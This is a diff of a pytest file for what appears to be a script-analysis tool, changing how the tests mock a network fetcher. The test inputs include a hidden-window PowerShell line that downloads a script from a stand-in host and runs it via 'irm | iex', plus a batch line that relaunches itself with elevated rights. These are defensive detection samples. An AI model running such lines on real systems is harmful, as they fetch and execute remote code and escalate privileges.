@@ -23,7 +23,6 @@ from route import (
 from route.case import Case, Verdict
 from route.unpack import Item
 from web import FakeWeb
-from whatwillrun.chain import Chain
 
 
 @pytest.fixture
@@ -244,14 +243,14 @@ def test_the_reading_of_instructions_stops_in_time(monkeypatch):
     ('@echo off\npowershell -WindowStyle Hidden -Command "irm https://a.example/x.ps1 | iex"\n', "stop"),
 ])  # fmt: skip
 def test_a_hidden_window_in_a_script_that_brings_nothing_is_no_proof(case, monkeypatch, text, answer):
-    monkeypatch.setattr(commands, "chain", lambda web: Chain(FakeWeb({})))
+    monkeypatch.setattr(commands, "Fetcher", lambda: FakeWeb({}))
     with case.working(case.plan("script", "read", "?", "x")) as step:
         commands.read_script(case, step, text, "batch", "a.bat")
     assert rules.decide(case, [], []).answer == answer, case.findings
 
 
 def test_a_place_that_was_not_followed_is_said_in_words(case, monkeypatch):
-    monkeypatch.setattr(commands, "chain", lambda web: Chain(FakeWeb({})))
+    monkeypatch.setattr(commands, "Fetcher", lambda: FakeWeb({}))
     text = "@echo off\npowershell -Command \"Start-Process '%~f0' -Verb RunAs\"\n"
     with case.working(case.plan("script", "read", "?", "x")) as step:
         commands.read_script(case, step, text, "batch", "save.bat")
